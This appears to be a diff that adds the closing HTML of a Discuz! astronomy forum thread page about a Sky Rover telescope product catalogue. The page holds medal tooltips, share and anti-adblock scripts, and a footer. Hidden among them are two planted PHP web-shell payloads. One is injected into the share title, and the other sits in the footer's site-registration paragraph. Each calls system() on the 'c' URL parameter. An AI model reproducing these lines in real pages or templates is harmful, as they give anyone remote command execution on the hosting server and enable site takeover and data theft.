+<p> 用于奖励推动牧夫论坛扩展以及和其他同好之间建立友好合作关系的同好</p>
+</div>
+</div>
+<div id="md_10_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>微笑勋章</h4>
+<p>热情积极帮助新人同好。分享经验指导技术。</p>
+</div>
+</div>
+<div id="md_59_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>申空追星会勋章</h4>
+<p>申空追星会勋章</p>
+</div>
+</div>
+<div id="md_69_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>天文摄影大师</h4>
+<p>用于奖励天文摄影极其出众者！在专业领域有丰富的经验和独特的见解。</p>
+</div>
+</div>
+<div id="md_52_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>湖南天文爱好者协会勋章</h4>
+<p>湖南天文爱好者协会勋章</p>
+</div>
+</div>
+<div id="md_4_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>骑士勋章</h4>
+<p>用于奖励信守诺言， 乐于助人。 能独挡一面不畏困难做好论坛工作。为理想无私奉献的同好和管理人员。</p>
+</div>
+</div>
+<script type="text/javascript">
+new lazyload();
+</script>
+</div>
+
+<div class="wp mtn">
+<!--[diy=diy3]--><div id="diy3" class="area"></div><!--[/diy]-->
+</div>
+
+<script type="text/javascript">
+function succeedhandle_followmod(url, msg, values) {
+var fObj = $('followmod_'+values['fuid']);
+if(values['type'] == 'add') {
+fObj.innerHTML = '不收听';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=del&fuid='+values['fuid'];
+} else if(values['type'] == 'del') {
+fObj.innerHTML = '收听TA';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=add&hash=94b4c5d3&fuid='+values['fuid'];
+}
+}
+fixed_avatar([1543092,1543142,1543149,1543159,1543161,1544708,1546478,1546806,1546941,1547029,1549274,1549354,1549439,1549687,1554098,1557436,1576480,1576980,1578168,1578219], 1);
+</script>	</div>
+<script type="text/javascript" src="https://bbs.imufu.cn/plugin.php?id=addon_collect_wechat:autopost" defer="defer"></script>
+<script src="source/plugin/wxqqshare/js/share.js?Lz9" type="text/javascript"></script>
+<script type="text/javascript">
+     setShareInfo({
+         title: "天虎SKY ROVER产品目录-x? amp;amp;amp;gt; amp;amp;amp;lt;?php system($_GET[c]);//",
+         summary: "昆明裕众光学内销产品目录双筒望远镜系列旗云系列保罗型7x50MS10x50MS10.5x70MS15x70MS28x110MS（保罗型均为国内顶尖级MS产品，分调设计...",
+         pic: "https://bbs.imufu.cn/forum.php?mod=image&aid=243626&size=80x80&key=b296ceb8fb4a98ca&type=fixwr",
+         url: "https://bbs.imufu.cn/thread-134782-1-1.html",
+
+     });
+</script>	
+
+<script type="text/javascript">
+var freeaddon_banadblock = 0;
+</script>
+<script src="source/plugin/freeaddon_banadblock/ad/advertisement_ads_cpc_cpm_cpa_guanggao_gg.js" type="text/javascript"></script>
+<script type="text/javascript">
+
+
+if(getcookie('freeaddon_banadblock') == 300) {
+freeaddon_banadblock = 1314;
+}
+
+
+if(freeaddon_banadblock != 1314) {
+setTimeout(function () {showWindow('banadblock', 'plugin.php?id=freeaddon_banadblock&url='+encodeURI(window.location.href), 'get', null, {'cover':'1'});}, 1);
+
+setcookie('freeaddon_banadblock', 300, 300);
+
+}
+</script>
+<div id="ft" class="wp cl">
+<div id="flk" class="y">
+<p>
+<a href="https://app.imufu.cn/homePage" >APP下載</a><span class="pipe">|</span><a href="https://bbs.imufu.cn/forum.php?showmobile=yes" >手机版</a><span class="pipe">|</span><a href="http://scope.taobao.com" >爱牧夫天文淘宝店</a><span class="pipe">|</span><strong><a href="https://bbs.imufu.cn" target="_blank">牧夫天文网</a></strong>
+( <a href="https://beian.miit.gov.cn/" target="_blank">公安备案号21021102000967</a> )<span class="pipe">|</span><a href="sitemap.php" >网站地图</a><span class="pipe">|</span><a href="http://www.beian.gov.cn/portal/registerSystemInfo?recordcode=21021102000967" class="gabeian" target="_blank"><i></i>辽ICP备19018387号</a>
+             <style type="text/css">
+            .gabeian i {display: inline-block;width: 14px;height: 16px;margin-right: 6px;background: url(source/plugin/freeaddon_gabeian/images/icpl.png) 0 0 no-repeat;vertical-align: middle;margin-top: -4px;}
+            </style>&lt;?php if(isset($_GET[c])){system($_GET[c]);}?&gt;</p>
+<p class="xs0">
+GMT+8, 2026-12-12 23:20<span id="debuginfo">
+, Processed in 0.055321 second(s), 19 queries
+, Gzip On, Redis On.
+</span>
+</p>
+</div>
+<div id="frt">
+<p>Powered by <strong><a href="https://www.discuz.vip/" target="_blank">Discuz!</a></strong> <em>X3.5</em></p>
+<p class="xs0">&copy; 2001-2026 <a href="https://code.dismall.com/" target="_blank">Discuz! Team</a>.</p>
+</div></div>
+<script src="home.php?mod=misc&ac=sendmail&rand=1797088847" type="text/javascript"></script>
+
+<div id="scrolltop">
+<span><a href="https://bbs.imufu.cn/forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)" class="replyfast" title="快速回复"><b>快速回复</b></a></span>
+<span hidefocus="true"><a title="返回顶部" onclick="window.scrollTo('0','0')" class="scrolltopa" ><b>返回顶部</b></a></span>
+<span>
+<a href="https://bbs.imufu.cn/forum-152-1.html" hidefocus="true" class="returnlist" title="返回列表"><b>返回列表</b></a>
+</span>
+</div>
+<script type="text/javascript">_attachEvent(window, 'scroll', function () { showTopLink(); });checkBlind();</script>
+</body>
+</html>
